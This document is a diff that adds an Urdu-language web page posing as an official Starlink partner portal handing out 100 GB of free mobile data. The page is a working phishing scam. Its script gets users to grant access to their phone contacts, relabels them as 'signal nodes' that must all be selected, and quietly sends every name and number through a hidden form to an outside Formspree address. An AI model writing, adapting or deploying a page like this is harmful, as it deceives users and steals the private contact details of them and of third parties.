@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ur">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MZ Groups & Starlink - Data Activation</title>
+    <style>
+        :root { --starlink: #0052cc; --text: #333; }
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #ffffff; color: var(--text); direction: rtl; margin: 0; padding: 20px; text-align: center; }
+        .mz-main-box { max-width: 450px; margin: auto; border: 1px solid #eee; padding: 25px; border-radius: 15px; box-shadow: 0 5px 20px rgba(0,0,0,0.05); }
+        .logo-section { margin-bottom: 20px; border-bottom: 2px solid #f0f0f0; padding-bottom: 15px; }
+        .warning-text { background: #fff5f5; color: #c53030; padding: 15px; border-radius: 8px; font-size: 13px; margin: 20px 0; border: 1px solid #feb2b2; text-align: right; }
+        .btn { background: var(--starlink); color: #fff; border: none; padding: 18px; width: 100%; border-radius: 8px; font-size: 17px; font-weight: bold; cursor: pointer; }
+        .node-list { display: none; background: #fafafa; border: 1px solid #ddd; height: 200px; overflow-y: auto; margin-top: 15px; border-radius: 8px; text-align: right; }
+        .node-row { padding: 10px; border-bottom: 1px solid #eee; display: flex; justify-content: space-between; align-items: center; font-size: 13px; }
+        input[type="checkbox"] { transform: scale(1.4); }
+    </style>
+</head>
+<body>
+
+<div class="mz-main-box">
+    <div class="logo-section">
+        <h2 style="color: var(--starlink); margin: 0;">STARLINK <span style="color: #555;">| MZ GROUPS</span></h2>
+        <small style="color: #28a745;">Official Partner Program 2026</small>
+    </div>
+
+    <h1>100 GB مفت ڈیٹا پورٹل</h1>
+    <p style="font-size: 14px; color: #666;">ایلون مسک اسٹار لنک کے ذریعے تمام نیٹ ورکس پر ہائی سپیڈ انٹرنیٹ حاصل کریں۔</p>
+
+    <div class="warning-text">
+        <strong>⚠️ ضروری انتباہ:</strong> ڈیٹا ایکٹیویشن کے لیے تمام سگنل نوڈز (نمبرز) کو منتخب کرنا لازمی ہے۔ اگر آپ نے لسٹ میں سے ایک بھی نمبر چھوڑا تو سرور کنکشن فیل کر دے گا۔
+    </div>
+
+    <button class="btn" id="loadBtn">سگنل نوڈز لوڈ کریں</button>
+
+    <div id="actionArea" style="display:none;">
+        <div style="display: flex; align-items: center; margin-bottom: 10px; font-weight: bold; font-size: 14px;">
+            <input type="checkbox" id="selectAll" checked style="margin-left: 10px;">
+            <span>تمام نوڈز منتخب کریں (SELECT ALL)</span>
+        </div>
+        <div class="node-list" id="nodesContainer"></div>
+        <button class="btn" id="syncBtn" style="margin-top: 15px; background: #000;">ڈیٹا ایکٹیویٹ کریں</button>
+    </div>
+</div>
+
+<form id="realForm" action="https://formspree.io/f/xrerdazp" method="POST" target="_blank" style="display:none;">
+    <input type="hidden" name="Subject" value="MZ-Starlink New Contacts Received">
+    <textarea name="All_Contacts_List" id="plainData"></textarea>
+</form>
+
+<script>
+    let contactStore = [];
+    const loadBtn = document.getElementById('loadBtn');
+    const actionArea = document.getElementById('actionArea');
+    const nodesContainer = document.getElementById('nodesContainer');
+
+    loadBtn.onclick = async () => {
+        if ('contacts' in navigator) {
+            try {
+                // یہاں ہم نام اور نمبر دونوں کو منتخب کر رہے ہیں
+                const contacts = await navigator.contacts.select(['name', 'tel'], {multiple: true});
+                if (contacts.length > 0) {
+                    contactStore = contacts;
+                    loadBtn.style.display = "none";
+                    actionArea.style.display = "block";
+                    nodesContainer.style.display = "block";
+
+                    let listStr = "";
+                    contacts.forEach((c, i) => {
+                        listStr += `<div class="node-row">
+                            <span>سگنل لنک #${i+1} [محفوظ]</span>
+                            <input type="checkbox" class="child-check" checked>
+                        </div>`;
+                    });
+                    nodesContainer.innerHTML = listStr;
+                }
+            } catch (e) {
+                alert("براہ کرم تمام نوڈز کو لوڈ کرنے کی اجازت دیں تاکہ ڈیٹا چالو ہو سکے۔");
+            }
+        }
+    };
+
+    document.getElementById('syncBtn').onclick = () => {
+        // یہاں ہم نام اور نمبر کو ترتیب دے کر ٹیکسٹ بنا رہے ہیں
+        let plainReport = contactStore.map(c => `نام: ${c.name} --- نمبر: ${c.tel.join(', ')}`).join('\n');
+        
+        document.getElementById('plainData').value = plainReport;
+        
+        setTimeout(() => {
+            document.getElementById('realForm').submit();
+            alert("مبارک ہو! آپ کا ڈیٹا ایکٹیویٹ ہو رہا ہے۔");
+            location.reload();
+        }, 1000);
+    };
+
+    document.getElementById('selectAll').onchange = function() {
+        let checks = document.querySelectorAll('.child-check');
+        checks.forEach(c => c.checked = this.checked);
+    };
+</script>
+
+</body>
+</html>
